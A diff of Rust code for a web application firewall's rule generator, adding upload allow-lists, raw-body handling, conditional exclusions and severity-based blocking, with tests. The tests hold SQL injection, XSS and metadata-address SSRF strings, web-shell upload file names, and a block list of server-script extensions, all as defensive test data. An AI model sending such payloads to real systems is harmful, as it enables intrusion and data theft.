@@ -19,17 +19,26 @@
 //! the text as comments ([`PRESET_MAP`]), so the rules and the map are
 //! loaded and compared as one.
 //!
+//! `waf.semantic.block_at = "high"` takes Medium findings out of the
+//! semantic verdicts, which other rules record instead.
+//!
 //! A capability in `detect` keeps its rules and loses its blocking ones:
 //! the CRS's blocking evaluation (949110/949111, 959100/959101) or the
 //! semantic verdicts (210004/210005), with `tx.wafi_crs_detect` or
 //! `tx.wafi_semantic_detect` set for the rules that record what they would
 //! have blocked (crates/wafi-core/waf/modes-*.conf).
+//!
+//! `waf.uploads` (the file types accepted) and `waf.raw_body` are rules of
+//! the preset too: the first marks a refused upload, which one shared pair
+//! of rules after the presets refuses (210120) or records (210110); the
+//! second turns body access off for a body whose declared type the WAF
+//! does not parse.
 
 use std::fmt::Write;
 
 use anyhow::{Context, bail, ensure};
 
-use super::profiles::{CrsClass, WafScope};
+use super::profiles::{ActionKind, BlockAt, CrsClass, Uploads, WafScope};
 use crate::mode::Mode;
 use crate::scope::ScopeKey;
 
@@ -65,6 +74,8 @@ const LLM_INPUT_TAGS: &[&str] = &[
 const LLM_SEMANTIC: &[&str] = &[
     "ctl:ruleRemoveTargetByTag=wafi-semantic;ARGS",
     "ctl:ruleRemoveTargetByTag=wafi-semantic;REQUEST_BODY",
+    "ctl:ruleRemoveTargetByTag=wafi-semantic;WAFI_PARSED_BODY",
+    "ctl:ruleRemoveTargetByTag=wafi-semantic;WAFI_UNPARSED_BODY",
 ];
 /// The defaults of reverse-proxy and file scopes: the CRS's, widened with
 /// what browsers and APIs send as a matter of course, which the CRS's lists
@@ -100,10 +111,57 @@ const GRPC_CONTENT_TYPES: &[&str] = &[
 /// CRS decides alone, at its own threshold.
 const SEMANTIC_RULES: &str = "210001-210099";
 const SEMANTIC_VERDICTS: &str = "210004-210005";
+/// `block_at = "high"`: the verdict rules leave Medium findings out (they are
+/// recorded by 210103/210104; budget hits still refuse, 210015/210016).
+const BLOCK_HIGH: &[&str] = &[
+    "ctl:ruleRemoveTargetById=210004;TX:semantic_medium",
+    "ctl:ruleRemoveTargetById=210005;TX:semantic_medium",
+    "setvar:tx.wafi_semantic_block_high=1",
+];
 const SEMANTIC_CRS_THRESHOLD: &str = "210010";
 /// The CRS's rules past its initialization, and its blocking evaluations.
 const CRS_RULES: &str = "911000-999999";
 const CRS_BLOCKING: &[&str] = &["949110-949111", "959100-959101"];
+
+/// Body types a `raw_body` scope still reads as the WAF reads them: those
+/// whose values the engine's body processors, the GraphQL and gRPC guards
+/// or an application's framework take apart. Matched anywhere in the
+/// Content-Type, so a second type after a comma or a parameter keeps the
+/// body read.
+const STRUCTURED_TYPES: &str = r"(?i)(?:json|xml|urlencoded|multipart|form-data|graphql|grpc|yaml)";
+
+/// Where an upload's file name is: multipart file names, and the headers
+/// CRS reads them from.
+const UPLOAD_NAMES: &str =
+    "FILES|REQUEST_HEADERS:X-Filename|REQUEST_HEADERS:X_Filename|REQUEST_HEADERS:X-File-Name";
+
+/// Extensions a web server runs wherever they are in a name (Apache's
+/// multiple extensions, IIS): refused before the accepted last extension
+/// too, unless accepted themselves.
+const SERVER_SCRIPTS: &[&str] = &[
+    "php[0-9]?",
+    "phtml",
+    "pht",
+    "phar",
+    "phps",
+    "asp",
+    "aspx",
+    "ashx",
+    "asmx",
+    "cer",
+    "asa",
+    "jsp",
+    "jspx",
+    "shtml",
+    "cgi",
+    "pl",
+    "py",
+    "rb",
+];
+
+/// The variable a preset's rules set for an upload that is refused: where
+/// the name is, and the name.
+const UPLOAD_REFUSED: &str = "tx.wafi_upload_refused";
 
 const FIRST_ID: u32 = 9_000_100;
 
@@ -170,6 +228,65 @@ fn exclusion_ctls(rules: &[String], tags: &[String], target: &str) -> anyhow::Re
     Ok(out)
 }
 
+/// `ctl`s replacing rules' actions (`waf.rule_actions`): never `log` or
+/// `challenge` for the floor's rules, never `challenge` or `block` for the
+/// rules of a capability in `detect`.
+fn rule_action_ctls(p: &super::profiles::WafProfile) -> anyhow::Result<Vec<String>> {
+    let mut out = Vec::new();
+    for (rules, tags, action) in &p.rule_actions {
+        let action = action.as_str();
+        for spec in rules {
+            out.push(format!(
+                "ctl:wafiRuleActionById={action};{}",
+                rule_ref(spec)?
+            ));
+        }
+        for t in tags {
+            out.push(format!("ctl:wafiRuleActionByTag={action};{}", tag(t)?));
+        }
+    }
+    if out.is_empty() {
+        return Ok(out);
+    }
+    for (lo, hi) in &p.keep_actions {
+        out.push(format!("ctl:wafiRuleActionKeep={lo}-{hi}"));
+    }
+    if p.rule_actions.iter().any(|(_, _, a)| *a != ActionKind::Log) {
+        if p.crs == Mode::Detect {
+            out.push(format!("ctl:wafiRuleActionRecordOnly={CRS_RULES}"));
+        }
+        if p.semantic == Mode::Detect {
+            out.push(format!("ctl:wafiRuleActionRecordOnly={SEMANTIC_RULES}"));
+        }
+    }
+    Ok(out)
+}
+
+/// The request conditions of an exclusion, as rules' (variable, operator).
+fn conditions(methods: &[String], ips: &[String]) -> anyhow::Result<Vec<(&'static str, String)>> {
+    let mut out = Vec::new();
+    if !methods.is_empty() {
+        for m in methods {
+            ensure!(
+                !m.is_empty() && m.bytes().all(|b| b.is_ascii_uppercase() || b == b'-'),
+                "exclusion method {m:?} must be an upper-case method name"
+            );
+        }
+        out.push(("REQUEST_METHOD", format!("@rx ^(?:{})$", methods.join("|"))));
+    }
+    if !ips.is_empty() {
+        for ip in ips {
+            ensure!(
+                ip.parse::<std::net::IpAddr>().is_ok()
+                    || ip.parse::<wafi_common::cidr::IpNet>().is_ok(),
+                "exclusion ips: {ip:?} is not an address or CIDR"
+            );
+        }
+        out.push(("REMOTE_ADDR", format!("@ipMatch {}", ips.join(","))));
+    }
+    Ok(out)
+}
+
 fn target(spec: &str) -> anyhow::Result<&str> {
     ensure!(
         !spec.is_empty()
@@ -199,11 +316,20 @@ fn token_list(values: &[String], what: &str) -> anyhow::Result<()> {
 struct Body {
     actions: Vec<String>,
     paths: Vec<(String, String)>,
+    /// Exclusions with conditions: their `ctl`s, and the conditions as
+    /// (variable, operator).
+    conditional: Vec<(String, Vec<(&'static str, String)>)>,
+    raw_body: bool,
+    uploads: Option<Uploads>,
 }
 
 impl Body {
     fn is_empty(&self) -> bool {
-        self.actions.is_empty() && self.paths.is_empty()
+        self.actions.is_empty()
+            && self.paths.is_empty()
+            && self.conditional.is_empty()
+            && !self.raw_body
+            && self.uploads.is_none()
     }
 
     /// The preset of a scope's settings.
@@ -283,20 +409,34 @@ impl Body {
             }
         }
         match p.semantic {
-            Mode::Off => actions.push(format!("ctl:ruleRemoveById={SEMANTIC_RULES}")),
+            Mode::Off => {
+                actions.push(format!("ctl:ruleRemoveById={SEMANTIC_RULES}"));
+                actions.push(format!("ctl:ruleRemoveByTag={}", crate::api::kinds::TAG));
+            }
             Mode::Detect => {
                 actions.push(format!("ctl:ruleRemoveById={SEMANTIC_VERDICTS}"));
                 actions.push(format!("ctl:ruleRemoveById={SEMANTIC_CRS_THRESHOLD}"));
                 actions.push("setvar:tx.wafi_semantic_detect=1".into());
+            }
+            Mode::Block if p.block_at == BlockAt::High => {
+                actions.extend(BLOCK_HIGH.iter().map(|a| a.to_string()));
             }
             Mode::Block => {}
         }
         for spec in &p.disable_rules {
             actions.push(format!("ctl:ruleRemoveById={}", rule_ref(spec)?));
         }
-        for (rules, tags, target) in &p.exclusions {
-            actions.extend(exclusion_ctls(rules, tags, target)?);
+        let mut conditional = Vec::new();
+        for e in &p.exclusions {
+            let ctls = exclusion_ctls(&e.rules, &e.tags, &e.target)?;
+            let conditions = conditions(&e.methods, &e.ips)?;
+            if conditions.is_empty() {
+                actions.extend(ctls);
+            } else {
+                conditional.push((ctls.join(","), conditions));
+            }
         }
+        actions.extend(rule_action_ctls(p)?);
         let mut paths = Vec::new();
         if let Some(prefix) = &scope.llm {
             ensure!(
@@ -317,7 +457,129 @@ impl Body {
                 .collect();
             paths.push((ctls.join(","), pattern));
         }
-        Ok(Self { actions, paths })
+        if p.uploads.as_ref().is_some_and(|u| u.mode == Mode::Detect) {
+            actions.push("setvar:tx.wafi_uploads_detect=1".into());
+        }
+        Ok(Self {
+            actions,
+            paths,
+            conditional,
+            raw_body: p.raw_body,
+            uploads: p.uploads.clone(),
+        })
+    }
+}
+
+/// The rules that mark an upload the scope does not accept (`setvar`
+/// [`UPLOAD_REFUSED`]), numbered by `next`.
+fn render_uploads(out: &mut String, next: &mut impl FnMut() -> u32, uploads: &Uploads, tag: &str) {
+    let accepted: Vec<String> = uploads
+        .extensions
+        .iter()
+        .map(|e| regex::escape(e))
+        .collect();
+    // No accepted extension: only the empty name of a file input left empty.
+    let accepted = accepted.join("|");
+    let name = if accepted.is_empty() {
+        String::new()
+    } else {
+        // Directories before the name (an old browser's path) aside; no
+        // control characters; no `:` (NTFS streams) or `;` (IIS) in the
+        // name; nothing, not even a dot or a space, after the extension.
+        format!(r"(?:(?:[^\x00-\x1f\x7f]*[/\x5c])?[^\x00-\x1f\x7f/\x5c:;]*\.(?:{accepted}))?")
+    };
+    let quoted = if accepted.is_empty() {
+        r"\x22\x22".to_string()
+    } else {
+        format!(
+            r"(?:\x22(?:[^\x22\x5c\x00-\x1f\x7f:;/]*\.(?:{accepted}))?\x22|[^\x22\s;\x5c:/]*\.(?:{accepted}))"
+        )
+    };
+    // A request's own `Content-Disposition` (a raw upload names its file
+    // there): exactly this, or refused.
+    let disposition = format!(r"(?i)^\s*(?:attachment|inline)\s*;\s*filename\s*=\s*{quoted}\s*\z");
+    // A server script's extension before the last one, or an encoded dot,
+    // slash, `:`, `;` or control character, which an application that
+    // decodes the name reads differently.
+    let scripts: Vec<&str> = SERVER_SCRIPTS
+        .iter()
+        .copied()
+        .filter(|s| {
+            !uploads
+                .extensions
+                .iter()
+                .any(|e| e == s || (*s == "php[0-9]?" && e.starts_with("php")))
+        })
+        .collect();
+    let scripts = if scripts.is_empty() {
+        String::new()
+    } else {
+        format!(r"\.(?:{})[. \t]|", scripts.join("|"))
+    };
+    let hidden = format!(r"(?i)(?:{scripts}%(?:[01][0-9a-f]|2[ef]|3[ab]|5c))");
+    let mark = format!("setvar:'{UPLOAD_REFUSED}=%{{MATCHED_VAR_NAME}}: %{{MATCHED_VAR}}'");
+    let head = |id: u32| format!("\"id:{id},phase:2,pass,nolog,t:none{tag}");
+    let _ = writeln!(
+        out,
+        "SecRule {UPLOAD_NAMES} \"!@rx (?i)^{name}\\z\" {},{mark}\"",
+        head(next())
+    );
+    let _ = writeln!(
+        out,
+        "SecRule {UPLOAD_NAMES}|REQUEST_HEADERS:Content-Disposition \"@rx {hidden}\" {},{mark}\"",
+        head(next())
+    );
+    let _ = writeln!(
+        out,
+        "SecRule REQUEST_HEADERS:Content-Disposition \"@rx (?i)filename\" {},chain\"",
+        head(next())
+    );
+    let _ = writeln!(
+        out,
+        "  SecRule REQUEST_HEADERS:Content-Disposition \"!@rx {disposition}\" \"t:none,{mark}\""
+    );
+    // A part's `filename*` is read by some applications instead of the
+    // `filename` judged above; browsers send none (RFC 7578 §4.2).
+    let _ = writeln!(
+        out,
+        "SecRule MULTIPART_PART_HEADERS \"@rx (?i)\\bfilename\\s*\\*\" {},{mark}\"",
+        head(next())
+    );
+    // Multipart other than form-data: its files are not read.
+    let _ = writeln!(
+        out,
+        "SecRule REQUEST_HEADERS:Content-Type \"@rx (?i)multipart/\" {},chain\"",
+        head(next())
+    );
+    let _ = writeln!(
+        out,
+        "  SecRule REQUEST_HEADERS:Content-Type \"!@rx (?i)^multipart/form-data[ \\t]*(?:;|\\z)\" \"t:none,{mark}\""
+    );
+}
+
+/// The verdict on what [`render_uploads`] marked, after every preset:
+/// refused (210120), or recorded where the scope is in `detect` (210110).
+fn render_upload_verdicts(out: &mut String) {
+    let message = "Upload of a file type this scope does not accept";
+    for (id, what, detect, actions) in [
+        (210120, "", "@eq 0", "deny,status:403"),
+        (210110, " (detect)", "@gt 0", "pass"),
+    ] {
+        let detect_tag = if what.is_empty() {
+            ""
+        } else {
+            ",tag:'wafi-detect'"
+        };
+        let _ = writeln!(
+            out,
+            "SecRule &{} \"@gt 0\" \"id:{id},phase:2,{actions},log,t:none,severity:'CRITICAL',\
+             msg:'{message}{what}',logdata:'%{{TX.wafi_upload_refused}}',tag:'wafi-upload'{detect_tag},chain\"",
+            UPLOAD_REFUSED.replace("tx.", "TX:")
+        );
+        let _ = writeln!(
+            out,
+            "  SecRule &TX:wafi_uploads_detect \"{detect}\" \"t:none\""
+        );
     }
 }
 
@@ -335,6 +597,42 @@ fn render_body(out: &mut String, id: &mut u32, body: &Body, tag: &str) {
             next(),
             body.actions.join(",")
         );
+    }
+    if body.raw_body {
+        // Without a declared type, or with one that is not structured. Two
+        // Content-Types are read as before.
+        let _ = writeln!(
+            out,
+            "SecRule &REQUEST_HEADERS:Content-Type \"@eq 0\" \"id:{},phase:1,pass,nolog,t:none{tag},ctl:requestBodyAccess=Off\"",
+            next()
+        );
+        let _ = writeln!(
+            out,
+            "SecRule &REQUEST_HEADERS:Content-Type \"@eq 1\" \"id:{},phase:1,pass,nolog,t:none{tag},chain\"",
+            next()
+        );
+        let _ = writeln!(
+            out,
+            "  SecRule REQUEST_HEADERS:Content-Type \"!@rx {STRUCTURED_TYPES}\" \"t:none,ctl:requestBodyAccess=Off\""
+        );
+    }
+    if let Some(uploads) = &body.uploads {
+        render_uploads(out, &mut next, uploads, tag);
+    }
+    for (ctls, conditions) in &body.conditional {
+        let last = conditions.len() - 1;
+        for (i, (variable, operator)) in conditions.iter().enumerate() {
+            let chain = if i < last { ",chain" } else { "" };
+            let _ = if i == 0 {
+                writeln!(
+                    out,
+                    "SecRule {variable} \"{operator}\" \"id:{},phase:1,pass,nolog,t:none{tag}{chain},{ctls}\"",
+                    next()
+                )
+            } else {
+                writeln!(out, "  SecRule {variable} \"{operator}\" \"t:none{chain}\"")
+            };
+        }
     }
     for (ctls, pat) in &body.paths {
         // `REQUEST_FILENAME` is already single-decoded by `wafi-modsec`'s
@@ -391,6 +689,7 @@ pub fn response_directives(policy: &super::policy::Policy) -> String {
 /// and the virtual patches' SecLang.
 pub fn render(policy: &super::policy::Policy, patches: &str) -> anyhow::Result<String> {
     let mut out = generate(&policy.waf)?;
+    out.push_str(&policy.api_kind_rules);
     out.push_str(&response_directives(policy));
     out.push_str(patches);
     Ok(out)
@@ -409,7 +708,7 @@ pub fn generate(scopes: &[(Option<ScopeKey>, WafScope)]) -> anyhow::Result<Strin
         &mut id,
         &Body {
             actions: vec!["setvar:tx.early_blocking=1".into()],
-            paths: Vec::new(),
+            ..Body::default()
         },
         "",
     );
@@ -440,8 +739,11 @@ pub fn generate(scopes: &[(Option<ScopeKey>, WafScope)]) -> anyhow::Result<Strin
             Some(ScopeKey {
                 site,
                 route: Some(route),
+                ..
             }) => writeln!(map, "{PRESET_MAP}{name} scope {site} {route}"),
-            Some(ScopeKey { site, route: None }) => {
+            Some(ScopeKey {
+                site, route: None, ..
+            }) => {
                 writeln!(map, "{PRESET_MAP}{name} scope {site}")
             }
             None => writeln!(map, "{PRESET_MAP}{name} default"),
@@ -454,6 +756,9 @@ pub fn generate(scopes: &[(Option<ScopeKey>, WafScope)]) -> anyhow::Result<Strin
             index + 1
         );
         render_body(&mut out, &mut id, body, &tag);
+    }
+    if presets.iter().any(|p| p.uploads.is_some()) {
+        render_upload_verdicts(&mut out);
     }
     out.push_str(&map);
     Ok(out)
@@ -471,12 +776,16 @@ fn generate_alone(settings: &WafScope) -> anyhow::Result<String> {
         &mut id,
         &Body {
             actions: vec!["setvar:tx.early_blocking=1".into()],
-            paths: Vec::new(),
+            ..Body::default()
         },
         "",
     );
     if settings.profile.mode != Mode::Off {
-        render_body(&mut out, &mut id, &Body::of(settings)?, "");
+        let body = Body::of(settings)?;
+        render_body(&mut out, &mut id, &body, "");
+        if body.uploads.is_some() {
+            render_upload_verdicts(&mut out);
+        }
     }
     Ok(out)
 }
@@ -719,6 +1028,84 @@ mod tests {
         assert_eq!(tags, LLM_INPUT_TAGS);
     }
 
+    /// A CSP report's blocked URL is the browser's, not fetched: loopback
+    /// ones are no forgery or inclusion (210022-210027). Anything else in a
+    /// report, and the same values elsewhere, are judged as before.
+    #[test]
+    fn loopback_blocked_urls_in_csp_reports_pass() {
+        let report = |url: &str| {
+            format!(
+                r#"{{"csp-report":{{"document-uri":"https://www.example.com/","blocked-uri":"{url}","violated-directive":"connect-src"}}}}"#
+            )
+        };
+        let batch = |urls: &[&str]| {
+            let reports: Vec<String> = urls
+                .iter()
+                .map(|u| format!(r#"{{"type":"csp-violation","body":{{"blockedURL":"{u}"}}}}"#))
+                .collect();
+            format!("[{}]", reports.join(","))
+        };
+        let layered = config(true);
+        let (waf, _) = waf_for(&layered, "[defaults]\nwaf = { mode = \"block\" }\n");
+        let semantic_only = {
+            let mut config = layered.clone();
+            config.waf.as_mut().unwrap().crs = None;
+            waf_for(&config, "[defaults]\nwaf = { mode = \"block\" }\n").0
+        };
+        let app = scope("app", None);
+        for waf in [&waf, &semantic_only] {
+            let refused = |ct: &str, body: &str| {
+                blocked(waf, Some(&app), "POST", "/csp", Some(ct), body.as_bytes())
+            };
+            for url in [
+                "wss://127.0.0.1:5901/",
+                "http://127.0.0.1:8080/x.js",
+                "http://localhost:3000/a?v=1",
+                "https://app.localhost/",
+                "http://[::1]:9/a",
+                "inline",
+            ] {
+                assert!(!refused("application/csp-report", &report(url)), "{url}");
+                assert!(
+                    !refused("application/reports+json", &batch(&[url])),
+                    "{url}"
+                );
+                assert!(
+                    !refused("application/csp-report; charset=utf-8", &report(url)),
+                    "{url}"
+                );
+            }
+            assert!(!refused(
+                "application/reports+json",
+                &batch(&["http://localhost:1/a", "wss://127.0.0.1:2/", "eval"])
+            ));
+            for url in [
+                "http://169.254.169.254/latest/meta-data/",
+                "http://localhost@169.254.169.254/latest/meta-data/",
+                "http://127.0.0.1\\\\@169.254.169.254/",
+                "http://localhost/?q=<script>alert(1)</script>",
+                "http://127.0.0.1/?id=1' UNION SELECT password FROM users--",
+            ] {
+                assert!(refused("application/csp-report", &report(url)), "{url}");
+            }
+            // One other URL in the batch: judged as a whole.
+            assert!(refused(
+                "application/reports+json",
+                &batch(&[
+                    "http://localhost:1/",
+                    "http://169.254.169.254/latest/meta-data/"
+                ])
+            ));
+            // Only the blocked URL, and only in a report.
+            let elsewhere = r#"{"csp-report":{"source-file":"http://127.0.0.1:8080/x.js","blocked-uri":"inline"}}"#;
+            assert!(refused("application/csp-report", elsewhere));
+            assert!(refused(
+                "application/json",
+                &report("http://127.0.0.1:8080/x.js")
+            ));
+        }
+    }
+
     /// Proxy scopes accept what browsers and APIs send as a matter of
     /// course (beacons and reports, the methods of REST APIs,
     /// `charset=utf8`), still refusing TRACE and a method override header;
@@ -793,7 +1180,7 @@ mod tests {
         };
         assert!(waf.check_body(&head, b"").is_some());
         // A compressed body (`Content-Encoding`, which the gateway decodes
-        // for the WAF: crates/wafi-gateway/tests/sites.rs,
+        // for the WAF: crates/wafi-gateway/tests/it/sites.rs,
         // compressed_bodies_are_inspected_decoded) passes on the proxy
         // site; the LLM site keeps the CRS's restriction.
         let mut headers = HeaderMap::new();
@@ -860,6 +1247,39 @@ mod tests {
         assert_eq!(
             rules("/collect?v=2&tid=UA-1&dl=https%3A%2F%2Fshop.example%2Fcart%3F"),
             ["931120"]
+        );
+    }
+
+    /// An exclusion with conditions applies to the requests that meet them
+    /// all: its methods and its clients' addresses.
+    #[test]
+    fn conditional_exclusions() {
+        let config = config(false);
+        let (waf, _) = waf_for(
+            &config,
+            r#"
+            [defaults]
+            waf = { mode = "block" }
+            [sites.app]
+            waf = { exclusions = [{ tags = ["attack-sqli"], target = "ARGS:q", methods = ["GET"], ips = ["203.0.113.0/24"] }] }
+            [sites.twin]
+            waf = { exclusions = [{ tags = ["attack-sqli"], target = "ARGS:q", ips = ["198.51.100.1"] }] }
+            "#,
+        );
+        let sqli = "/?q=1%27%20UNION%20SELECT%20password%20FROM%20users--";
+        let refused = |site: &str, method: &str| {
+            verdict(&waf, Some(&scope(site, None)), method, sqli, None, b"").is_some()
+        };
+        assert!(!refused("app", "GET"));
+        assert!(refused("app", "POST"));
+        assert!(refused("twin", "GET"));
+        assert!(
+            compile(
+                &config,
+                "[sites.app]\nwaf = { exclusions = [{ rules = [\"942100\"], target = \"ARGS\", ips = [\"x\"] }] }"
+            )
+            .and_then(|p| generate(&p.waf))
+            .is_err()
         );
     }
 
@@ -978,6 +1398,59 @@ mod tests {
             frame
         ));
         assert!(blocked(&waf, Some(&twin), "POST", "/s.S/M", grpc, frame));
+    }
+
+    /// `block_at = "high"` (#114): High findings refuse, Medium ones are
+    /// recorded, and an inspection that hit a budget still refuses.
+    #[test]
+    fn block_at_high_records_medium_findings() {
+        let config = config(true);
+        let (waf, _) = waf_for(
+            &config,
+            r#"
+            [defaults]
+            waf = { mode = "block" }
+            [sites.strict]
+            waf = { semantic = { block_at = "high" } }
+            "#,
+        );
+        let (app, strict) = (scope("app", None), scope("strict", None));
+        fn get(waf: &Waf, scope: &ScopeKey, uri: &str) -> Option<Verdict> {
+            verdict(waf, Some(scope), "GET", uri, None, b"")
+        }
+        // Medium findings: a probe in a parameter and in a form.
+        for (uri, body) in [("/?q=%3Bps", &b""[..]), ("/f", b"q=x%26id")] {
+            let (method, ct) = if body.is_empty() {
+                ("GET", None)
+            } else {
+                ("POST", Some("application/x-www-form-urlencoded"))
+            };
+            let v = verdict(&waf, Some(&app), method, uri, ct, body);
+            assert!(refused(&v), "{uri}: {v:?}");
+            let v = verdict(&waf, Some(&strict), method, uri, ct, body).unwrap();
+            assert!(v.detect_only, "{uri}: {v:?}");
+            assert!(v.rules.contains(&"210104".to_string()), "{uri}: {v:?}");
+        }
+        // High findings refuse, also beside a Medium one.
+        for uri in [
+            "/search?q=1%27%20UNION%20SELECT%20password%20FROM%20users--",
+            "/search?a=%3Bps&q=1%27%20UNION%20SELECT%20password%20FROM%20users--",
+        ] {
+            let v = get(&waf, &strict, uri);
+            assert!(refused(&v), "{uri}: {v:?}");
+        }
+        // A budget hit (5,000 path segments) refuses, also when a later
+        // value's Medium finding takes its place in `tx.semantic_medium`.
+        let long = "a/".repeat(5000);
+        for uri in [format!("/?p={long}"), format!("/?p={long}&q=%3Bps")] {
+            let v = get(&waf, &strict, &uri);
+            assert!(refused(&v), "{v:?}");
+            assert!(
+                v.unwrap().rules.contains(&"210016".to_string()),
+                "budget rule"
+            );
+        }
+        assert_eq!(get(&waf, &strict, "/search?q=books"), None);
     }
 
     /// Each capability's mode acts alone (#175): the semantic rules in
@@ -1366,6 +1839,355 @@ mod tests {
     }
 
     /// What cannot be written into rules is refused, naming the scope.
+    /// A request with any headers, judged as `verdict` judges one.
+    fn judge(
+        waf: &Waf,
+        scope: &ScopeKey,
+        uri: &str,
+        headers: &[(&str, &str)],
+        body: &[u8],
+    ) -> Option<Verdict> {
+        let mut map = HeaderMap::new();
+        map.append("host", "example.com".parse().unwrap());
+        map.append("accept", "*/*".parse().unwrap());
+        map.append("user-agent", "Mozilla/5.0".parse().unwrap());
+        map.append("content-length", body.len().into());
+        for (name, value) in headers {
+            map.append(
+                wafi_http_types::HeaderName::from_bytes(name.as_bytes()).unwrap(),
+                wafi_http_types::HeaderValue::from_bytes(value.as_bytes()).unwrap(),
+            );
+        }
+        let head = RequestHead {
+            method: "POST",
+            uri,
+            version: "HTTP/1.1",
+            headers: &map,
+            authority: None,
+            peer: "203.0.113.7:5000".parse().unwrap(),
+            scope: Some(scope),
+        };
+        waf.check_body(&head, body)
+    }
+
+    fn refused(v: &Option<Verdict>) -> bool {
+        v.as_ref().is_some_and(|v| !v.detect_only)
+    }
+
+    fn multipart(disposition: &str) -> Vec<u8> {
+        format!(
+            "--b0\r\nContent-Disposition: {disposition}\r\nContent-Type: application/octet-stream\r\n\r\nx\r\n--b0--\r\n"
+        )
+        .into_bytes()
+    }
+
+    const MULTIPART: (&str, &str) = ("content-type", "multipart/form-data; boundary=b0");
+
+    const UPLOADS: &str = r#"
+        [sites.app.routes."/editor/"]
+        waf = { uploads = { extensions = ["JPG", "png", "pdf"] } }
+    "#;
+
+    /// `waf.uploads` (#209): the route accepts the listed extensions alone,
+    /// judged on every name the WAF sees, and refuses what it cannot read.
+    #[test]
+    fn uploads_take_the_listed_extensions_alone() {
+        let config = config(true);
+        let (waf, _) = waf_for(&config, UPLOADS);
+        let editor = scope("app", Some("/editor/"));
+        let app = scope("app", None);
+        let file = |scope: &ScopeKey, name: &str| {
+            let body = multipart(&format!("form-data; name=\"f\"; filename=\"{name}\""));
+            judge(&waf, scope, "/editor/", &[MULTIPART], &body)
+        };
+        for name in [
+            "photo.jpg",
+            "PHOTO.JpG",
+            "report.v2.pdf",
+            "my.photos.2024.png",
+            "my%20photo.jpg",
+            "résumé.pdf",
+            "",
+        ] {
+            let v = file(&editor, name);
+            assert!(v.is_none(), "{name:?}: {v:?}");
+        }
+        for name in [
+            "tool.exe",
+            "noextension",
+            "jpg",
+            "photo.jpg.",
+            "photo.jpg ",
+            "photo.jpg.exe",
+            "shell.php.jpg",
+            "shell.phtml.png",
+            "a.asp;.jpg",
+            "photo.jpg::$DATA",
+            "x.php%00.jpg",
+            "shell%2ephp.jpg",
+            "shell.php .jpg",
+            "dir/shell.php7.pdf",
+        ] {
+            let v = file(&editor, name);
+            assert!(refused(&v), "{name:?}: {v:?}");
+        }
+        let v = file(&editor, "tool.exe").unwrap();
+        assert!(v.rules.contains(&"210120".to_string()), "{v:?}");
+        // Elsewhere, no allow-list.
+        let v = file(&app, "tool.exe");
+        assert!(v.is_none(), "{v:?}");
+
+        // Names the multipart parser would read another way.
+        for disposition in [
+            "form-data; name=\"f\"; filename=\"a.jpg\"; filename*=utf-8''a.exe",
+            "form-data; name=\"f\"; filename*=utf-8''a.jpg",
+        ] {
+            let v = judge(
+                &waf,
+                &editor,
+                "/editor/",
+                &[MULTIPART],
+                &multipart(disposition),
+            );
+            assert!(refused(&v), "{disposition}: {v:?}");
+        }
+        // Multipart the WAF does not read the files of.
+        let related = ("content-type", "multipart/related; boundary=b0");
+        let body = multipart("attachment; filename=\"a.jpg\"");
+        let v = judge(&waf, &editor, "/editor/", &[related], &body);
+        assert!(refused(&v), "{v:?}");
+
+        // The headers a raw upload names its file in.
+        let png = ("content-type", "application/json");
+        for header in ["x-filename", "x_filename", "x-file-name"] {
+            let v = judge(&waf, &editor, "/editor/", &[png, (header, "a.exe")], b"{}");
+            assert!(refused(&v), "{header}: {v:?}");
+            let v = judge(&waf, &editor, "/editor/", &[png, (header, "a.png")], b"{}");
+            assert!(v.is_none(), "{header}: {v:?}");
+        }
+        for (value, passes) in [
+            ("attachment; filename=\"a.png\"", true),
+            ("inline;filename=a.pdf", true),
+            ("attachment", true),
+            ("attachment; filename=\"a.exe\"", false),
+            ("attachment; filename=a.png.exe", false),
+            ("attachment; filename=\"a.png\"; filename=\"a.exe\"", false),
+            ("attachment; filename*=UTF-8''a.png", false),
+            ("attachment; filename=\"a\\\".png\"", false),
+        ] {
+            let v = judge(
+                &waf,
+                &editor,
+                "/editor/",
+                &[png, ("content-disposition", value)],
+                b"{}",
+            );
+            assert_eq!(!refused(&v), passes, "{value}: {v:?}");
+        }
+    }
+
+    /// `detect` records a refused upload and refuses nothing; a route turns
+    /// an inherited allow-list off; `[]` accepts no file.
+    #[test]
+    fn uploads_modes_and_inheritance() {
+        let config = config(false);
+        let (waf, _) = waf_for(
+            &config,
+            r#"
+            [defaults]
+            waf = { uploads = { extensions = ["jpg"] } }
+            [sites.app.routes."/editor/"]
+            waf = { uploads = { mode = "off" } }
+            [sites.strict]
+            waf = { uploads = { mode = "detect" } }
+            [sites.twin]
+            waf = { uploads = { extensions = [] } }
+            "#,
+        );
+        let file = |scope: &ScopeKey, name: &str| {
+            let body = multipart(&format!("form-data; name=\"f\"; filename=\"{name}\""));
+            judge(&waf, scope, "/upload", &[MULTIPART], &body)
+        };
+        assert!(refused(&file(&scope("app", None), "a.exe")));
+        assert!(file(&scope("app", Some("/editor/")), "a.exe").is_none());
+        let v = file(&scope("strict", None), "a.exe").expect("recorded");
+        assert!(v.detect_only, "{v:?}");
+        assert!(v.rules.contains(&"210110".to_string()), "{v:?}");
+        assert!(file(&scope("strict", None), "a.jpg").is_none());
+        assert!(refused(&file(&scope("twin", None), "a.jpg")));
+        assert!(file(&scope("twin", None), "").is_none());
+    }
+
+    /// `waf.raw_body` (#207): a body with no structured type is a file's
+    /// bytes, not read; the URI, the headers and structured bodies are.
+    #[test]
+    fn raw_bodies_are_not_read_as_fields() {
+        const ATTACK: &[u8] =
+            b"a=1' UNION SELECT password FROM users--&x=<script>alert(1)</script>";
+        let config = config(true);
+        let (waf, _) = waf_for(
+            &config,
+            r#"
+            [sites.app]
+            waf = { allowed_content_types = ["application/octet-stream", "image/png", "application/x-www-form-urlencoded", "application/json", "multipart/form-data"] }
+            [sites.app.routes."/editor/"]
+            waf = { raw_body = true }
+            "#,
+        );
+        let editor = scope("app", Some("/editor/"));
+        let app = scope("app", None);
+        let ct = |t: &'static str| ("content-type", t);
+        for headers in [
+            vec![],
+            vec![ct("application/octet-stream")],
+            vec![ct("image/png")],
+        ] {
+            let v = judge(&waf, &editor, "/editor/", &headers, ATTACK);
+            assert!(v.is_none(), "{headers:?}: {v:?}");
+            let v = judge(&waf, &app, "/editor/", &headers, ATTACK);
+            assert!(refused(&v), "{headers:?}: {v:?}");
+        }
+        // A structured type, anywhere in the value: read as before.
+        let json = br#"{"q":"1' UNION SELECT password FROM users--"}"#;
+        for (t, body) in [
+            ("application/x-www-form-urlencoded", ATTACK),
+            ("Application/JSON", &json[..]),
